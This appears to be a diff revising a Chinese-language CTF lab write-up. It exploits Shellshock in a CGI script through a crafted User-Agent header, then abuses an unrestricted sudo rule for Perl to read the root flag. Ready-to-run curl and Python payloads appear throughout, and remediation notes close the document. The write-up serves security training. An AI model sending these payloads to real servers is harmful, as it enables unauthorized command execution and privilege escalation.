@@ -1,142 +1,123 @@
 # Maintenance Audit 题解
 
-## 端口扫描
+本题从初始靶机开始，目标是利用公开服务取得目标普通用户的命令执行上下文，检查 sudo 授权，并读取 Root Flag。整个过程通过 HTTP 请求完成，不需要先完成其他题目或建立 SSH 会话。
 
-启动靶机后，将当前实例的私网 IP 保存为 `TARGET_IP`，在攻击沙箱中扫描目标的 TCP 服务。
+## 端口与 Web 侦察
+
+启动靶机后，在攻击沙箱中设置当前实例分配的私网地址：
 
 ~~~bash
 $ read -r -p 'Target IP: ' TARGET_IP
-$ nmap -sV -p- "$TARGET_IP"
+$ nmap -sC -sV -p- "$TARGET_IP"
 ~~~
 
-当前靶机的两个主要监听端口如下（服务字段为当前配置核对结果，不是新录制的扫描日志）：
+当前靶机开放 HTTP TCP 80 和 SSH TCP 2222。SSH 禁用密码与键盘交互认证，本题不依赖 SSH 登录。
+
+~~~bash
+$ curl -i "http://$TARGET_IP/"
+~~~
+
+首页返回 HTTP 200，页面只有简短提示：
 
 ~~~text
-PORT      STATE SERVICE
-80/tcp    open  http
-2222/tcp  open  ssh
+Don't Bug Me!
 ~~~
 
-先访问 HTTP 服务。目标的 SSH 服务未提供密码登录入口，因此不需要在初始阶段尝试 SSH 登录。
+页面没有链接到维护脚本。继续枚举目录和 CGI 脚本：
 
 ~~~bash
-$ curl -sS "http://$TARGET_IP/"
+$ ffuf -w /usr/share/wordlists/dirb/common.txt:FUZZ -u "http://$TARGET_IP/FUZZ/" -ic
 ~~~
 
-首页只有 `Don't Bug Me!` 等少量内容，没有直接链接到后台维护程序。
-
-## 发现 CGI 脚本
-
-使用目录字典寻找 CGI 目录，再检查其中的脚本文件。以下以已安装 Gobuster 和 SecLists 的沙箱为例（字典路径按实际安装位置调整）：
+重点观察 cgi-bin。当前目录不允许列出文件，可能返回 403；这只说明目录列表被禁止，不代表目录内的脚本无法访问。
 
 ~~~bash
-$ WORDLIST=/usr/share/seclists/Discovery/Web-Content/common.txt
-$ gobuster dir -u "http://$TARGET_IP/" -w "$WORDLIST"
-$ gobuster dir -u "http://$TARGET_IP/cgi-bin/" -w "$WORDLIST" -x sh
+$ ffuf -w /usr/share/wordlists/dirb/small.txt:FUZZ -u "http://$TARGET_IP/cgi-bin/FUZZ.sh" -ic
 ~~~
 
-目录本身可能返回 403 或 404，并不代表其中的脚本不可访问。若所选字典未收录目标文件名，需更换字典；上述枚举命令不是本轮实测记录。
-
-识别到 `user.sh` 后，访问该资源确认它的正常行为：
+当前目标中能发现 user.sh。用普通 GET 请求确认它确实是动态 CGI，而不是静态页面：
 
 ~~~bash
 $ curl -i "http://$TARGET_IP/cgi-bin/user.sh"
 ~~~
 
-响应中的关键内容为 HTTP 200 和 `Just an uptime test script`，后面是随实例运行时间变化的 uptime 输出。至此可以确认这不是静态 HTML，而是一个生成系统状态信息的后台脚本。
+响应中的固定内容为：
 
-## 从 CGI 到系统身份
+~~~text
+HTTP/1.1 200 OK
+Content-Type: text/plain
 
-该训练环境使用 Apache CGI 调用未修补的 GNU Bash 4.3。Apache 会将 HTTP 请求相关字段传递给 CGI 进程；Shellshock（CVE-2014-6271）的根因是旧版 Bash 导入环境中的函数定义时没有正确限制解析边界。
-
-为了观察 CGI 响应并逐步检查身份和授权，可以使用 Python 标准库发送 HTTP 请求。将下列代码保存为 `cgi_client.py`。仅对本题分配的隔离靶机使用。
-
-~~~python
-import urllib.error
-import urllib.request
-
-BASE = input("Target URL (assigned private lab instance): ").rstrip("/")
-
-def request(path, user_agent=None):
-    req = urllib.request.Request(BASE + path)
-    if user_agent:
-        req.add_header("User-Agent", user_agent)
-    try:
-        with urllib.request.urlopen(req, timeout=12) as response:
-            return response.status, response.read().decode("utf-8", errors="replace")
-    except urllib.error.HTTPError as error:
-        return error.code, error.read().decode("utf-8", errors="replace")
-
-
-def shellshock(command):
-    # Apache passes User-Agent to the genuine CGI process as HTTP_USER_AGENT.
-    # Vulnerable Bash 4.3 parses the function-shaped value before user.sh runs.
-    payload = "() { :;}; printf 'Content-Type: text/plain\\r\\n\\r\\n'; " + command
-    return request("/cgi-bin/user.sh", payload)
+Just an uptime test script
 ~~~
 
-启动交互式 Python 会话，输入本题靶机的完整 HTTP URL：
+正文后面还有 uptime 输出；运行时间和负载会随实例变化，不应把某次动态数值当作固定答案。
+
+## Shellshock：通过 HTTP Header 执行命令
+
+Apache 的原生 mod_cgi 会将 HTTP 请求头转换为 CGI 环境变量。User-Agent 对应 HTTP_USER_AGENT。当前脚本由未修补的 GNU Bash 4.3 执行；CVE-2014-6271 的问题是 Bash 导入环境中的函数定义时，错误地继续解析定义之后的内容。
+
+因此，利用请求不需要先登录 SSH，也不需要建立反向 Shell。攻击端只需将函数形状的环境值放进 User-Agent，后面的命令就会在 CGI 进程的身份下执行。下面的 printf 先输出 CGI 响应头分隔符，避免命令结果被 Apache 当作无效响应头。
 
 ~~~bash
-$ python3 -i cgi_client.py
-Target URL (assigned private lab instance): http://<靶机私网 IP>
+$ curl -i \
+  -H "User-Agent: () { :;}; printf 'Content-Type: text/plain\\r\\n\\r\\n'; /usr/bin/id" \
+  "http://$TARGET_IP/cgi-bin/user.sh"
 ~~~
 
-在该会话中进行身份检查：
+响应正文应包含目标系统身份：
 
-~~~pycon
->>> status, identity = shellshock("/usr/bin/id")
->>> print(status)
-200
->>> print(identity)
-uid=1001(shelly) ...
+~~~text
+uid=1001(shelly)
 ~~~
 
-上面仅展示响应中的关键身份字段，省略其余输出。`shelly` 是目标 CGI 进程的 Linux 用户。此后的操作沿用同一 HTTP 执行上下文，不需要建立 SSH 或反向 Shell。
+这条 id 输出来自目标 HTTP 响应。它证明命令由 CGI 进程以 shelly 身份执行；它不是攻击沙箱本机的 id，也不表示已经获得交互式 Shell。
 
-## 检查 sudo 权限
+## 枚举 sudo 授权
 
-继续使用同一会话中的现有请求辅助函数，查看目标普通用户的 sudo 授权。
+Shellshock 提供的是每次 HTTP 请求触发一次命令执行的能力，因此这里的 sudo 也必须通过 CGI 请求发给目标执行。不要在攻击沙箱直接输入 sudo -l；那样检查的是沙箱自己的授权。
 
-~~~pycon
->>> status, sudo_rules = shellshock("/usr/bin/sudo -n -l")
->>> print(status)
-200
->>> print(sudo_rules)
-...
+~~~bash
+$ curl -sS \
+  -H "User-Agent: () { :;}; printf 'Content-Type: text/plain\\r\\n\\r\\n'; /usr/bin/sudo -n -l" \
+  "http://$TARGET_IP/cgi-bin/user.sh"
+~~~
+
+目标授权列表中的关键规则为：
+
+~~~text
 (root) NOPASSWD: /usr/bin/perl
-...
 ~~~
 
-这里的授权列表只保留本题相关字段。`-n` 表示不交互询问密码，`-l` 表示列出授权。实际 sudoers 规则允许 `shelly` 以 root 身份执行 Perl，且没有约束其参数。
+-l 表示列出当前用户的 sudo 授权，-n 表示不进行交互式密码询问。该规则允许 shelly 以 root 身份运行 /usr/bin/perl，而且没有限制 Perl 的参数。由于 Perl 是通用解释器，这项授权实际上允许用户选择要由 root 执行的 Perl 程序。
 
-问题不只是免密，而是授权对象为通用解释器。即使程序路径固定，允许调用者决定解释器所执行的逻辑仍然意味着授权范围过大。
+## 通过 Perl 读取 Root Flag
 
-## 验证 Root Flag
+不需要启动交互式 root shell。利用 sudo 授权的 Perl 直接读取受保护文件即可；这也是当前靶机的网络 E2E 所验证的路径。
 
-当前目标的 Root Flag 存放于 `/root/root.txt`，文件属于 root，权限为 `0600`。这一阶段使用 Perl 的文件读取功能确认实际权限。在刚才的 Python 会话中输入以下代码：
-
-~~~python
-root_command = (
-    "/usr/bin/sudo -n /usr/bin/perl -e "
-    "'open(F, q{<}, q{/root/root.txt}) or die $!; print while <F>'"
-)
-status, root_flag = shellshock(root_command)
+~~~bash
+$ curl -sS \
+  -H "User-Agent: () { :;}; printf 'Content-Type: text/plain\\r\\n\\r\\n'; /usr/bin/sudo -n /usr/bin/perl -e 'open(F, q{<}, q{/root/root.txt}) or die \$!; print while <F>'" \
+  "http://$TARGET_IP/cgi-bin/user.sh"
 ~~~
 
-查看返回结果：
+响应正文返回当前实例的 Root Flag：
 
-~~~pycon
->>> print(status)
-200
->>> print(root_flag)
+~~~text
 TTP{...}
 ~~~
 
-`TTP{...}` 表示省略的实际 Flag，并非标准答案。以当前实例的真实响应为准，提交其中完整的 Root Flag 即可完成本题。
+提交实际响应中的完整值即可完成本题。这里的 Perl 进程由 sudo 以 root 身份执行，读取的是靶机容器内的 /root/root.txt；并不代表获得了宿主机权限。
 
 ## 漏洞原因与修复
 
-初始问题是 CGI 请求数据经过旧版 Bash 的不安全函数导入逻辑进入执行边界，应升级 Bash 并移除不必要的 CGI 功能。最终权限问题则来自 sudo 对通用 Perl 解释器的宽泛授权，应改用具备固定功能、受保护且限制输入的维护程序。
+Shellshock 使攻击者能够借助 CGI 请求头触发旧版 Bash 的命令执行；sudoers 又将通用 Perl 解释器不受参数限制地授权给普通用户以 root 身份运行。两者是独立的安全边界问题。
 
-参考：[RFC 3875](https://datatracker.ietf.org/doc/html/rfc3875)、[CVE-2014-6271](https://access.redhat.com/security/cve/cve-2014-6271)、[sudoers(5)](https://man7.org/linux/man-pages/man5/sudoers.5.html)。
+应升级 Bash、移除不必要的 CGI，并撤销对通用解释器的宽泛 sudo 授权。确需委派维护操作时，应使用管理员拥有且普通用户不可修改的固定程序，只允许必要的参数和资源访问。
+
+## 参考资料
+
+- dua2z3rr，Shocker Walkthrough - Shellshock Vulnerability & Perl Sudo Exploitation（2025-10-22 发布，2026-09-01 更新）：https://dua2z3rr.github.io/posts/Shocker-Walkthrough/
+- Strikoder，Shocker writeup & walkthrough：https://strikoder.com/writeups/shocker
+- RFC 3875 §4.1.18：https://datatracker.ietf.org/doc/html/rfc3875#section-4.1.18
+- CVE-2014-6271：https://access.redhat.com/security/cve/cve-2014-6271
+- sudoers(5)：https://man7.org/linux/man-pages/man5/sudoers.5.html
